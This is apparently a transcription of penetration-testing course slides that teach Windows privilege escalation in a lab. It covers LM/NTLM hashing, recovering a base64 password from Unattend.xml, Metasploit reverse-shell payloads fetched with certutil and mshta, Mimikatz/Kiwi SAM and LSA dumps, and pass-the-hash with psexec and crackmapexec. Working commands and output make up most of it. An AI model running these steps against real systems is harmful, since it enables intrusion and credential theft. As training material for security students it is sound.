+      - The password is broken into two seven-character chunks.
+      - All characters are then converted into uppercase.
+      - Each chunk is then hashed separately with the DES algorithm.
+
+  • LM hashing is generally considered to be a weak protocol and can easily be
+    cracked, primarily because the password hash does not include salts,
+    consequently making brute-force and rainbow table attacks effective against
+    LM hashes.
+
+[2] LM (LANMAN) — hashing diagram
+
+        Password123
+             |
+     +-------+--------+
+     |                |
+   PASSWO           RD123
+     |                |
+    DES              DES
+     |                |
+   HASH1            HASH2
+     +-------+--------+
+             |
+          LM Hash
+
+  (diagram text as shown: "Password123", "PASSWO", "RD123", "DES", "HASH1",
+   "HASH2", "LM Hash")
+
+
+PAGE 55
+======
+
+[1] NTLM (NTHASH)
+
+NTLM is a collection of authentication protocols that are utilized in Windows to
+facilitate authentication between computers. The authentication process involves
+using a valid username and password to authenticate successfully.
+
+From Windows Vista onwards, Windows disables LM hashing and utilizes NTLM hashing.
+
+When a user account is created, it is encrypted using the MD4 hashing algorithm,
+while the original password is disposed of.
+
+NTLM improves upon LM in the following ways:
+
+  • Does not split the hash in to two chunks.
+  • Case sensitive.
+  • Allows the use of symbols and unicode characters.
+
+[2] NTLM (NTHASH) — hashing diagram
+
+        !Passw0rd123!
+             |
+            MD4
+             |
+           HASH
+             |
+        NTLM Hash
+
+  (diagram text as shown: "!Passw0rd123!", "MD4", "HASH", "NTLM Hash")
+
+
+PAGE 56
+======
+
+[1] WINDOWS CONFIGURATION FILES
+
+  • Windows can automate a variety of repetitive tasks, such as the mass rollout
+    or installation of Windows on many systems.
+
+  • This is typically done through the use of the Unattended Windows Setup
+    utility, which is used to automate the mass installation/deployment of
+    Windows on systems.
+
+  • This tool utilizes configuration files that contain specific configurations
+    and user account credentials, specifically the Administrator account's
+    password.
+
+  • If the Unattended Windows Setup configuration files are left on the target
+    system after installation, they can reveal user account credentials that can
+    be used by attackers to authenticate with Windows target legitimately.
+
+[2] UNATTENDED WINDOWS SETUP
+
+  • The Unattended Windows Setup utility will typically utilize one of the
+    following configuration files that contain user account and system
+    configuration information:
+
+      - C:\Windows\Panther\Unattend.xml
+      - C:\Windows\Panther\Autounattend.xml
+
+  • As a security precaution, the passwords stored in the Unattended Windows
+    Setup configuration file may be encoded in base64.
+
+
+PAGE 57
+======
+
+[1] (command prompt — local accounts and current privileges of the student user)
+
+Microsoft Windows [Version 10.0.17763.1457]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Users\student>net user
+
+User accounts for \\PRIV-ESC
+
+-------------------------------------------------------------------------------
+Administrator            DefaultAccount           Guest
+student                  WDAGUtilityAccount
+The command completed successfully.
+
+C:\Users\student>whoami /privs
+ERROR: Invalid argument/option - '/privs'.
+Type "WHOAMI /?" for usage.
+
+C:\Users\student>whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                    State
+============================= ============================== ========
+SeShutdownPrivilege           Shut down the system           Disabled
+SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+SeIncreaseWorkingSetPrivilege Increase a process working set Disabled
+
+C:\Users\student>
+
+[2] (terminal — payload generated and served over HTTP)
+
+root@attackdefense:~# msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.5.2 LPORT=1234 -f exe > payload.exe
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 510 bytes
+Final size of exe file: 7168 bytes
+
+root@attackdefense:~# ls
+Desktop  payload.exe  thinclient_drives
+
+root@attackdefense:~# python -m SimpleHTTPServer 80
+Serving HTTP on 0.0.0.0 port 80 ...
+
+[3] (command prompt — payload downloaded with certutil)
+
+C:\Users\student>cd Desktop
+C:\Users\student\Desktop>certutil -urlcache -f http://10.10.5.2/payload.exe payload.exe
+****  Online  ****
+CertUtil: -URLCache command completed successfully.
+
+C:\Users\student\Desktop>
+
+
+PAGE 58
+======
+
+[1] (terminal — handler receives the x64 session)
+
+msf5 > use multi/handler
+Using configured payload generic/shell_reverse_tcp
+msf5 exploit(multi/handler) > set payload windows/x64/meterpreter/reverse_tcp
+payload => windows/x64/meterpreter/reverse_tcp
+msf5 exploit(multi/handler) > set LPORT 1234
+LPORT => 1234
+msf5 exploit(multi/handler) > set LHOST 10.10.5.2
+LHOST => 10.10.5.2
+msf5 exploit(multi/handler) > run
+
+[*] Started reverse TCP handler on 10.10.5.2:1234
+[*] Sending stage (201283 bytes) to 10.2.27.165
+[*] Meterpreter session 1 opened (10.10.5.2:1234 -> 10.2.27.165:49718) at 2021-12-30 04:52:18 +0530
+
+[2] (meterpreter — Panther directory listed, unattend.xml downloaded)
+
+Listing: C:\Windows\Panther
+===============================================
+
+  Mode              Size       Type  Last modified              Name
+  ----              ----       ----  -------------              ----
+  100666/rw-rw-rw-  68         fil   2020-10-27 10:43:44 +0530  Contents0.dir
+  100666/rw-rw-rw-  12038      fil   2018-11-15 05:35:39 +0530  DDACLSys.log
+  100666/rw-rw-rw-  24494      fil   2020-10-27 10:43:44 +0530  MainQueueOnline.que
+  40777/rwxrwxrwx   0          dir   2018-11-14 12:25:59 +0530  Unattend
+  40777/rwxrwxrwx   0          dir   2018-11-15 05:35:25 +0530  UnattendGC
+  40777/rwxrwxrwx   0          dir   2018-11-15 05:38:25 +0530  actionqueue
+  100666/rw-rw-rw-  2229       fil   2018-11-15 05:35:28 +0530  diagerr.xml
+  100666/rw-rw-rw-  4296       fil   2018-11-15 05:35:28 +0530  diagwrn.xml
+  100666/rw-rw-rw-  10006528   fil   2018-11-15 05:33:39 +0530  setup.etl
+  40777/rwxrwxrwx   0          dir   2018-11-15 05:35:28 +0530  setup.exe
+  100666/rw-rw-rw-  83991      fil   2018-11-15 05:35:28 +0530  setupact.log
+  100666/rw-rw-rw-  142        fil   2018-11-15 05:35:28 +0530  setuperr.log
+  100666/rw-rw-rw-  16640      fil   2020-10-27 10:43:04 +0530  setupinfo
+  100666/rw-rw-rw-  3519       fil   2020-10-29 10:29:18 +0530  unattend.xml
+
+meterpreter > download unattend.xml
+[*] Downloading: unattend.xml -> unattend.xml
+[*] Downloaded 3.44 KiB of 3.44 KiB (100.0%): unattend.xml -> unattend.xml
+[*] download   : unattend.xml -> unattend.xml
+
+
+PAGE 59
+======
+
+[1] (terminal — the downloaded unattend.xml opened; the frame starts in the middle of
+    the file)
+
+      <Description>AMD CCC Setup</Description>
+      <CommandLine>%AppsRoot%:\BootCamp\Drivers\ATI\ATIGraphics\Bin64\ATISetup.exe -Install</CommandLine>
+      <Order>1</Order>
+      <RequiresUserInput>false</RequiresUserInput>
+    </SynchronousCommand>
+    <SynchronousCommand wcm:action="add">
+      <Description>BootCamp setup</Description>
+      <CommandLine>%AppsRoot%:\BootCamp\setup.exe</CommandLine>
+      <Order>2</Order>
+      <RequiresUserInput>false</RequiresUserInput>
+    </SynchronousCommand>
+  </FirstLogonCommands>
+  <AutoLogon>
+    <Password>
+      <Value>QWRtaW5AMTIz</Value>
+      <PlainText>false</PlainText>
+    </Password>
+    <Enabled>true</Enabled>
+    <Username>administrator</Username>
+  </AutoLogon>
+  </component>
+  </settings>
+</unattend>
+root@attackdefense:~#
+
+[2] (terminal — base64 password decoded, then authenticated with psexec)
+
+root@attackdefense:~# base64 -d password.txt
+Admin@123
+root@attackdefense:~# psexec.py Adminstrator@10.2.27.165
+Impacket v0.9.22.dev1+20200929.152157.fe642b24 - Copyright 2020 SecureAuth Corporation
+
+Password:
+[-] SMB SessionError: STATUS_LOGON_FAILURE(The attempted logon is invalid. This is either due to a bad username or authentication information.)
+
+root@attackdefense:~# psexec.py Administrator@10.2.27.165
+Impacket v0.9.22.dev1+20200929.152157.fe642b24 - Copyright 2020 SecureAuth Corporation
+
+Password:
+[*] Requesting shares on 10.2.27.165.....
+[*] Found writable share ADMIN$
+[*] Uploading file RqpvcxVy.exe
+[*] Opening SVCManager on 10.2.27.165.....
+[*] Creating service AGcb on 10.2.27.165.....
+[*] Starting service AGcb.....
+[!] Press help for extra shell commands
+Microsoft Windows [Version 10.0.17763.1457]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>whoami
+nt authority\system
+
+C:\Windows\system32>
+
+
+PAGE 60
+======
+
+[1] (lab steps 3-4 — PowerSploit PowerUp.ps1, and its console output on the target)
+
+We are running as a student user. The PowerSploit framework and Powerup.ps1
+scripts are provided.
+
+Step 3: We will run the powerup.ps1 Powershell script to find privilege escalation
+vulnerability.
+
+Commands:
+
+cd .\Desktop\PowerSploit\Privesc\
+ls
+
+PS C:\Users\student> cd .\Desktop\PowerSploit\Privesc\
+PS C:\Users\student\Desktop\PowerSploit\Privesc> ls
+
+    Directory: C:\Users\student\Desktop\PowerSploit\Privesc
+
+Mode                LastWriteTime         Length Name
+----                -------------         ------ ----
+10/27/2020  10:09 AM                   26768 Get-System.ps1
+10/27/2020  10:09 AM                  600580 PowerUp.ps1
+10/27/2020  10:09 AM                    1659 Privesc.psd1
+10/27/2020  10:09 AM                      67 Privesc.psm1
+10/27/2020  10:09 AM                    4569 README.md
+
+Step 4: Import PowerUp.ps1 script and Invoke-PrivescAudit function.
+
+Commands:
+
+powershell -ep bypass (PowerShell execution policy bypass)
+. .\PowerUp.ps1
+Invoke-PrivescAudit
+
+PS C:\Users\student\Desktop\PowerSploit\Privesc> powershell -ep bypass
+Windows PowerShell
+Copyright (C) Microsoft Corporation. All rights reserved.
+
+PS C:\Users\student\Desktop\PowerSploit\Privesc> . .\PowerUp.ps1
+PS C:\Users\student\Desktop\PowerSploit\Privesc> Invoke-PrivescAudit
+
+ModifiablePath
+--------------
+\Users\student\AppData\Local\Microsoft\WindowsApps
+[screenshot ends here]
+
+
+PAGE 61
+======
+
+[1] (lab steps 6-7 — decoding the administrator password and using runas)
+
+Step 6: Decoding administrator password using Powershell.
+
+Commands:
+
+$password='QWRtaW5AMTIz'
+$password=[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($password))
+echo $password
+
+PS C:\Users\student\Desktop\PowerSploit\Privesc> $password='QWRtaW5AMTIz'
+PS C:\Users\student\Desktop\PowerSploit\Privesc> $password=[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($password))
+PS C:\Users\student\Desktop\PowerSploit\Privesc> echo $password
+Admin@123
+
+PS C:\Users\student\Desktop\PowerSploit\Privesc>
+
+The administrator password is "Admin@123".
+
+Step 7: We are running a command prompt as an administrator user using discovered
+credentials.
+
+Commands:
+
+runas.exe /user:administrator cmd
+Admin@123
+whoami
+
+PS C:\Users\student\Desktop\PowerSploit\Privesc> runas.exe /user:administrator cmd
+Enter the password for administrator:
+Attempting to start cmd as user "PRIV-ESC\administrator" ...
+
+PS C:\Users\student\Desktop\PowerSploit\Privesc>
+
+    Administrator: cmd (running as PRIV-ESC\administrator)
+    Microsoft Windows [Version 10.0.17763.1457]
+    (c) 2018 Microsoft Corporation. All rights reserved.
+
+    C:\Windows\system32>whoami
+    priv-esc\administrator
+
+    C:\Windows\system32>
+
+
+PAGE 62
+======
+
+[1] (lab step 8 — hta_server started; commands given and the console output)
+
+We are running cmd.exe as an administrator.
+Switch to the Kali Machine.
+
+Step 8: Running the hta_server module to gain the meterpreter shell. Start
+msfconsole.
+
+Commands:
+
+msfconsole -q
+use exploit/windows/misc/hta_server
+exploit
+
+"This module hosts an HTML Application (HTA) that when opened will run a payload
+via Powershell."
+
+msfconsole -q
+msf6 > use exploit/windows/misc/hta_server
+[*] No payload configured, defaulting to windows/meterpreter/reverse_tcp
+msf6 exploit(windows/misc/hta_server) > exploit
+
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+[*] Started reverse TCP handler on 10.10.31.2:4444
+[*] Using URL: http://10.10.31.2:8080/Bn75UONL80NS.hta
+msf6 exploit(windows/misc/hta_server) > [*] Server started.
+
+Copy the generated payload i.e "http://10.10.31.2:8080/Bn75UONL80NS.hta" and run it
+on cmd.exe with mshta command to gain the meterpreter shell.
+
+Switch to Target Machine.
+
+Step 9: Gaining a meterpreter shell.
+
+Command:
+
+mshta.exe http://10.10.31.2:8080/Bn75UONL80NS.hta
+
+Note: You need to use your own metasploit HTA server link.
+
+
+PAGE 63
+======
+
+[1] (lab step 10 — session obtained through mshta, then the flag is read)
+
+We can expect a meterpreter shell.
+
+msfconsole -q
+msf6 > use exploit/windows/misc/hta_server
+[*] No payload configured, defaulting to windows/meterpreter/reverse_tcp
+msf6 exploit(windows/misc/hta_server) > exploit
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+[*] Started reverse TCP handler on 10.10.31.2:4444
+[*] Using URL: http://10.10.31.2:8080/Bn75UONL80NS.hta
+
+msf6 exploit(windows/misc/hta_server) > [*] Server started.
+[*] 10.0.23.57    hta_server - Delivering Payload
+[*] Sending stage (176198 bytes) to 10.0.23.57
+[*] Meterpreter session 1 opened (10.10.31.2:4444 -> 10.0.23.57:49755) at 2024-07-18 11:03:36 +0530
+
+Step 10: Find the flag.
+
+Commands:
+
+sessions -i 1
+cd /
+cd C:\\Users\\Administrator\\Desktop
+dir
+cat flag.txt
+
+msf6 exploit(windows/misc/hta_server) > sessions -i 1
+[*] Starting interaction with 1...
+
+meterpreter > cd /
+meterpreter > cd C:\\Users\\Administrator\\Desktop
+meterpreter > dir
+Listing: C:\Users\Administrator\Desktop
+===============================================
+
+  Mode              Size  Type  Last modified              Name
+  ----              ----  ----  -------------              ----
+  100666/rw-rw-rw-  282   fil   2020-10-27 15:14:30 +0530  desktop.ini
+  100666/rw-rw-rw-  32    fil   2020-11-07 12:33:58 +0530  flag.txt
+
+meterpreter > cat flag.txt
+097ab83639dce0ab3429cb0349493f60
+
+meterpreter >
+
+
+PAGE 64
+======
+
+[1] MIMIKATZ
+
+  • Mimikatz is a Windows post-exploitation tool written by Benjamin Delpy
+    (@gentilkiwi). It allows for the extraction of clear-text passwords, hashes
+    and Kerberos tickets from memory.
+
+  • The SAM (Security Account Manager) database, is a database file on Windows
+    systems that stores hashed user passwords.
+
+  • Mimikatz can be used to extract hashes from the lsass.exe process memory where
+    hashes are cached.
+
+  • We can utilize the pre-compiled mimikatz executable, alternatively, if we have
+    access to a meterpreter session on a Windows target, we can utilize the
+    inbuilt meterpreter extension Kiwi.
+
+Note: Mimikatz will require elevated privileges in order to run correctly.
+
+[2] (terminal — badblue exploit delivers a session on 10.2.18.199)
+
+msf6 exploit(windows/http/badblue_passthru) > set RHOSTS 10.2.18.199
+RHOSTS => 10.2.18.199
+msf6 exploit(windows/http/badblue_passthru) > exploit
+
+[*] Started reverse TCP handler on 10.10.5.2:4444
+[*] Trying target BadBlue EE 2.7 Universal...
+[*] Sending stage (175174 bytes) to 10.2.18.199
+[*] Meterpreter session 1 opened (10.10.5.2:4444 -> 10.2.18.199:49874) at 2021-12-31 03:56:20 +0530
+
+
+PAGE 65
+======
+
+[1] (meterpreter — migrate into lsass.exe to become SYSTEM)
+
+meterpreter > sysinfo
+Computer        : ATTACKDEFENSE
+OS              : Windows 2016+ (10.0 Build 17763).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 1
+Meterpreter     : x86/windows
+meterpreter > getuid
+Server username: ATTACKDEFENSE\Administrator
+meterpreter > pgrep lsass
+788
+meterpreter > migrate 788
+[*] Migrating from 5108 to 788...
+[*] Migration completed successfully.
+meterpreter > getuid
+Server username: NT AUTHORITY\SYSTEM
+
+meterpreter >
+
+[2] (meterpreter — kiwi extension loaded)
+
+meterpreter > load kiwi
+Loading extension kiwi...
+  .#####.   mimikatz 2.2.0 20191125 (x64/windows)
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > http://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )
+  '#####'        > http://pingcastle.com / http://mysmartlogon.com   ***/
+
+Success.
+
+meterpreter >
+
+
+PAGE 66
+======
+
+[1] (meterpreter — kiwi command list)
+
+        timestomp                   Manipulate file MACE attributes
+
+Kiwi Commands
+=============
+
+  Command                Description
+  -------                -----------
+  creds_all              Retrieve all credentials (parsed)
+  creds_kerberos         Retrieve Kerberos creds (parsed)
+  creds_livessp          Retrieve Live SSP creds
+  creds_msv              Retrieve LM/NTLM creds (parsed)
+  creds_ssp              Retrieve SSP creds
+  creds_tspkg            Retrieve TsPkg creds (parsed)
+  creds_wdigest          Retrieve WDigest creds (parsed)
+  dcsync                 Retrieve user account information via DCSync (unparsed)
+  dcsync_ntlm            Retrieve user account NTLM hash, SID and RID via DCSync
+  golden_ticket_create   Create a golden kerberos ticket
+  kerberos_ticket_list   List all kerberos tickets (unparsed)
+  kerberos_ticket_purge  Purge any in-use kerberos tickets
+  kerberos_ticket_use    Use a kerberos ticket
+  kiwi_cmd               Execute an arbitary mimikatz command (unparsed)
+  lsa_dump_sam           Dump LSA SAM (unparsed)
+  lsa_dump_secrets       Dump LSA secrets (unparsed)
+  password_change        Change the password/hash of a user
+  wifi_list              List wifi profiles/creds for the current user
+  wifi_list_shared       List shared wifi profiles/creds (requires SYSTEM)
+
+meterpreter >
+
+[2] (meterpreter — creds_all output)
+
+[+] Running as SYSTEM
+[*] Retrieving all credentials
+
+msv credentials
+===============
+
+Username        Domain           NTLM                              SHA1
+--------        ------           ----                              ----
+Administrator   ATTACKDEFENSE    e3c61a68f1b89ee6c8ba9507378dc88d  fab62275e30d286c09d30d8fece82664eb34323ef
+
+wdigest credentials
+===================
+
+Username        Domain           Password
+--------        ------           --------
+(null)          (null)           (null)
+ATTACKDEFENSE$  WORKGROUP        (null)
+Administrator   ATTACKDEFENSE    (null)
+
+kerberos credentials
+====================
+
+Username        Domain           Password
+--------        ------           --------
+(null)          (null)           (null)
+Administrator   ATTACKDEFENSE    (null)
+attackdefense$  WORKGROUP        (null)
+
+meterpreter >
+
+
+PAGE 67
+======
+
+[1] (meterpreter — SAM database dumped through kiwi)
+
+meterpreter > lsa_dump_sam
+[+] Running as SYSTEM
+[*] Dumping SAM
+Domain  : ATTACKDEFENSE
+SysKey  : 377af0de68bdc918d22c57a263d38326
+Local SID : S-1-5-21-3688751335-3073641799-161370460
+SAMKey  : 858f5bda5c99e45094a6a1387241a33d
+
+RID  : 000001f4 (500)
+User : Administrator
+  Hash NTLM: e3c61a68f1b89ee6c8ba9507378dc88d
+
+RID  : 000001f5 (501)
+User : Guest
+
+RID  : 000001f7 (503)
+User : DefaultAccount
+
+RID  : 000001f8 (504)
+User : WDAGUtilityAccount
+  Hash NTLM: 58f8e0214224aebc2c5f82fb7cb47ca1
+
+RID  : 000003f0 (1008)
+User : student
+  Hash NTLM: bd4ca1fbe028f3c5066467a7f6a73b0b
+
+meterpreter >
+
+
+[2] (meterpreter — LSA secrets dumped; byte dumps as printed, wrapped lines indented)
+
+meterpreter > lsa_dump_secrets
+[+] Running as SYSTEM
+[*] Dumping LSA secrets
+Domain  : ATTACKDEFENSE
+SysKey  : 377af0de68bdc918d22c57a263d38326
+
+Local name  : ATTACKDEFENSE ( S-1-5-21-3688751335-3073641799-161370460 )
+Domain name : WORKGROUP
+
+Policy subsystem is : 1.18
+LSA Key(s) : 1, default {47980b9c-8bd1-89c9-bfb5-0c4fca25e625}
+  [00] {47980b9c-8bd1-89c9-bfb5-0c4fca25e625} 247e7be223db5e50291fc0fcec276ff8236c32a8a6183c5a0d0b6b044590ce06
+
+Secret  : DPAPI_SYSTEM
+cur/hex : 01 00 00 00 34 5e 65 80 f9 04 a4 8c a5 0e 6c 74 6c d2 c3 b8 8e 7a ca c3 a3 3b 0e 6e 0a 64 f3 12 fc c7
+          92 67 a3 2f d5 d1 e4 41 33 ac
+
+full: 345e6580f904a48ca50e6c746cd2c3b88e7acac3a33b0e6e0a64f312fcc79267a32fd5d1e44133ac
+
+m/u : 345e6580f904a48ca50e6c746cd2c3b88e7acac3 / a33b0e6e0a64f312fcc79267a32fd5d1e44133ac
+
+old/hex : 01 00 00 00 c1 3a 28 e3 94 7b 64 5d 94 29 b4 c9 1c 9b 0c b1 b6 5a aa 2c 34 4d ee ed 86 74 0f 12 25 37
+          8c 38 69 b3 b4 53 b6 37 86 44
+
+full: c13a28e3947b645d9429b4c91c9b0cb1b65aaa2c344deeed86740f1225378c3869b3b453b6378644
+
+m/u : c13a28e3947b645d9429b4c91c9b0cb1b65aaa2c / 344deeed86740f1225378c3869b3b453b6378644
+
+Secret  : NL$KM
+
+cur/hex : 8d d2 8e 67 54 58 89 b1 c9 53 b9 5b 46 a2 b3 66 d4 3b 95 80 92 7d 67 78 b7 1d f9 2d a5 55 b7 a3 61 aa
+          4d 86 95 85 43 86 e3 12 9e c4 91 cf 9a 5b d8 bb 0d ae fa d3 41 e0 d8 66 3d 19 75 a2 d1 b2
+
+old/hex : 8d d2 8e 67 54 58 89 b1 c9 53 b9 5b 46 a2 b3 66 d4 3b 95 80 92 7d 67 78 b7 1d f9 2d a5 55 b7 a3 61 aa
+          4d 86 95 85 43 86 e3 12 9e c4 91 cf 9a 5b d8 bb 0d ae fa d3 41 e0 d8 66 3d 19 75 a2 d1 b2
+
+meterpreter >
+
+
+PAGE 68
+======
+
+[1] (meterpreter — mimikatz uploaded and started from a shell)
+
+meterpreter > cd C:\\
+meterpreter > mkdir Temp
+Creating directory: Temp
+meterpreter > cd Temp
+meterpreter > upload /usr/share/windows-resources/mimikatz/x64/mimikatz.exe
+[*] uploading  : /usr/share/windows-resources/mimikatz/x64/mimikatz.exe -> mimikatz.exe
+[*] Uploaded 1.25 MiB of 1.25 MiB (100.0%): /usr/share/windows-resources/mimikatz/x64/mimikatz.exe -> mimikatz.exe
+[*] uploaded   : /usr/share/windows-resources/mimikatz/x64/mimikatz.exe -> mimikatz.exe
+
+meterpreter > shell
+Process 1872 created.
+Channel 2 created.
+Microsoft Windows [Version 10.0.17763.1457]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Temp>dir
+ Volume in drive C has no label.
+ Volume Serial Number is 9E32-0E96
+
+ Directory of C:\Temp
+
+12/30/2021  10:32 PM    <DIR>          .
+12/30/2021  10:32 PM    <DIR>          ..
+12/30/2021  10:32 PM         1,309,448 mimikatz.exe
+               1 File(s)      1,309,448 bytes
+               2 Dir(s)  15,777,939,456 bytes free
+
+C:\Temp>.\mimikatz.exe
+
+[2] (mimikatz — SAM dump with supplemental Kerberos credentials)
+
+Privilege '20' OK
+
+mimikatz # lsadump::sam
+Domain : ATTACKDEFENSE
+SysKey : 377af0de68bdc918d22c57a263d38326
+Local SID : S-1-5-21-3688751335-3073641799-161370460
+SAMKey : 858f5bda5c99e45094a6a1387241a33d
+
+RID  : 000001f4 (500)
+User : Administrator
+  Hash NTLM: e3c61a68f1b89ee6c8ba9507378dc88d
+
+Supplemental Credentials:
+* Primary:NTLM-Strong-NTOWF *
+    Random Value : ed1f5e64aad3727f03522bbddc080d77
+
+* Primary:Kerberos-Newer-Keys *
+    Default Salt : ATTACKDEFENSEAdministrator
+    Default Iterations : 4096
+    Credentials
+        aes256_hmac       (4096) : f566d48c0c62f88d997e9e56b52eed1696aead09df3100982bcfc5920655da5d
+        aes128_hmac       (4096) : bf0ca9e206e82ce481c818070bef0855
+        des_cbc_md5       (4096) : 6d570d08df8979fe
+    OldCredentials
+        aes256_hmac       (4096) : 69d101a02f3f4648bf9875ff10c1cd268d3f500c3253ab862222a9e1bb3740247
+        aes128_hmac       (4096) : 3c3fd899ff7ff004ed44e9e48ff868a5ddc
+        des_cbc_md5       (4096) : 9b808ffb9e0cbb3b5
+    OlderCredentials
+        aes256_hmac       (4096) : 4cbbe8ad8482ca76952b08cd9103ba91af35c9d8b21a3d49c332e072618a9fad
+
+
+PAGE 69
+======
+
+[1] (mimikatz — LSA secrets, same secret set as the kiwi dump on page 67)
+
+mimikatz # lsadump::secrets
+Domain : ATTACKDEFENSE
+SysKey : 377af0de68bdc918d22c57a263d38326
+
+Local name  : ATTACKDEFENSE ( S-1-5-21-3688751335-3073641799-161370460 )
+Domain name : WORKGROUP
+
+Policy subsystem is : 1.18
+LSA Key(s) : 1, default {47980b9c-8bd1-89c9-bfb5-0c4fca25e625}
+  [00] {47980b9c-8bd1-89c9-bfb5-0c4fca25e625} 247e7be223db5e50291fc0fcec276ff8236c32a8a6183c5a0d0b6b044590ce06
+
+Secret  : DPAPI_SYSTEM
+[the DPAPI_SYSTEM cur/hex, full, m/u and old/hex values are identical to the
+ ones printed on page 67]
+
+Secret  : NL$KM
+[the NL$KM cur/hex and old/hex values are identical to the ones printed on
+ page 67]
+
+mimikatz #
+
+[2] (mimikatz — sekurlsa::logonpasswords, DWM-1 logon session)
+
+mimikatz # sekurlsa::logonpasswords
+
+Authentication Id : 0 ; 59099 (00000000:0000e6db)
+Session           : Interactive from 1
+User Name         : DWM-1
+Domain            : Window Manager
+Logon Server      : (null)
+Logon Time        : 12/30/2021 10:22:22 PM
+SID               : S-1-5-90-0-1
+
+        msv :
+        tspkg :
+        wdigest :
+         * Username : ATTACKDEFENSE$
+         * Domain   : WORKGROUP
+         * Password : (null)
+
+        kerberos :
+        ssp :
+        credman :
+
+
+PAGE 70
+======
+
+[1] (terminal — badblue exploit against demo.ine.local; session, privileges, and
+    migration into lsass.exe)
+
+rhosts = demo.ine.local
+msf6 exploit(windows/http/badblue_passthru) > run
+
+[*] Started reverse TCP handler on 10.10.47.3:4444
+[*] Trying target BadBlue EE 2.7 Universal...
+[*] Sending stage (176198 bytes) to 10.5.19.235
+[*] Meterpreter session 1 opened (10.10.47.3:4444 -> 10.5.19.235:49909) at 2026-11-14 16:53:43 +0530
+
+meterpreter > getuid
+Server username: ATTACKDEFENSE\Administrator
+
+meterpreter > getprivs
+
+Enabled Process Privileges
+==========================
+
+Name
+----
+SeBackupPrivilege
+SeChangeNotifyPrivilege
+SeCreateGlobalPrivilege
+SeCreatePagefilePrivilege
+SeCreateSymbolicLinkPrivilege
+SeDebugPrivilege
+SeDelegateSessionUserImpersonatePrivilege
+SeImpersonatePrivilege
+SeIncreaseBasePriorityPrivilege
+SeIncreaseQuotaPrivilege
+SeIncreaseWorkingSetPrivilege
+SeLoadDriverPrivilege
+SeManageVolumePrivilege
+SeProfileSingleProcessPrivilege
+SeRemoteShutdownPrivilege
+SeRestorePrivilege
+SeSecurityPrivilege
+SeShutdownPrivilege
+SeSystemEnvironmentPrivilege
+SeSystemProfilePrivilege
+SeSystemtimePrivilege
+SeTakeOwnershipPrivilege
+SeTimeZonePrivilege
+SeUndockPrivilege
+
+meterpreter > migrate -N lsass.exe
+[*] Migrating from 4964 to 604...
+[*] Migration completed successfully.
+
+meterpreter >
+
+
+PAGE 71
+======
+
+[1] PASS-THE-HASH
+
+  • Pass-the-hash is an exploitation technique that involves capturing or
+    harvesting NTLM hashes or clear-text passwords and utilizing them to
+    authenticate with the target legitimately.
+
+  • We can use multiple tools to facilitate a Pass-The-Hash attack:
+
+      - Metasploit PSExec module
+      - Crackmapexec
+
+  • This technique will allow us to obtain access to the target system via
+    legitimate credentials as opposed to obtaining access via service
+    exploitation.
+
+[2] (meterpreter — SAM dumped again, and the two hashes copied into a text editor)
+
+[+] Running as SYSTEM
+[*] Dumping SAM
+Domain : ATTACKDEFENSE
+SysKey : 377af0de68bdc918d22c57a263d38326
+Local SID : S-1-5-21-3688751335-3073641799-161370460
+SAMKey : 858f5bda5c99e45094a6a1387241a33d
+
+RID  : 000001f4 (500)
+User : Administrator
+  Hash NTLM: e3c61a68f1b89ee6c8ba9507378dc88d
+
+RID  : 000001f5 (501)
+User : Guest
+
+RID  : 000001f7 (503)
+User : DefaultAccount
+
+RID  : 000001f8 (504)
+User : WDAGUtilityAccount
+  Hash NTLM: 58f8e0214224aebc2c5f82fb7cb47ca1
+
+RID  : 000003f0 (1008)
+User : student
+  Hash NTLM: bd4ca1fbe028f3c5066467a7f6a73b0b
+
+meterpreter >
+
+  (text editor window)
+
+    Administrator: e3c61a68f1b89ee6c8ba9507378dc88d
+    Student: bd4ca1fbe028f3c5066467a7f6a73b0b
+
+[3] (text editor content, close-up)
+
+Administrator: e3c61a68f1b89ee6c8ba9507378dc88d
+Student: bd4ca1fbe028f3c5066467a7f6a73b0b
+
+
+PAGE 72
+======
+
+[1] (terminal — psexec with the Native upload target and the Administrator hash)
+
+msf6 exploit(windows/smb/psexec) > set target
+
+set target 0                set target 4                  set target Native\ upload
+set target 1                set target Automatic          set target PowerShell
+set target 2                set target Command
+set target 3                set target MOF\ upload
+
+msf6 exploit(windows/smb/psexec) > set target Native\ upload
+target => Native upload
+msf6 exploit(windows/smb/psexec) > exploit
+
+[*] Started reverse TCP handler on 10.10.5.2:4422
+[*] 10.2.28.132:445 - Connecting to the server...
+[*] 10.2.28.132:445 - Authenticating to 10.2.28.132:445 as user 'Administrator'...
+[!] 10.2.28.132:445 - peer_native_os is only available with SMB1 (current version: SMB3)
+[*] 10.2.28.132:445 - Uploading payload... wbULPeQK.exe
+[*] 10.2.28.132:445 - Created \wbULPeQK.exe...
+[*] Sending stage (175174 bytes) to 10.2.28.132
+[+] 10.2.28.132:445 - Service started successfully...
+[*] 10.2.28.132:445 - Deleting \wbULPeQK.exe...
+[*] Meterpreter session 2 opened (10.10.5.2:4422 -> 10.2.28.132:50091) at 2021-12-31 04:32:35 +0530
+
+[2] (terminal — crackmapexec SMB pass-the-hash)
+
+root@attackdefense:~# crackmapexec smb 10.2.28.132 -u Administrator -H "e3c61a68f1b89ee6c8ba9507378dc88d"
+10.2.28.132  445  ATTACKDEFENSE  Windows 10.0 Build 17763 x64 (name:ATTACKDEFENSE) (domain:AttackDefense) (signing:False) (SMBv1:False)
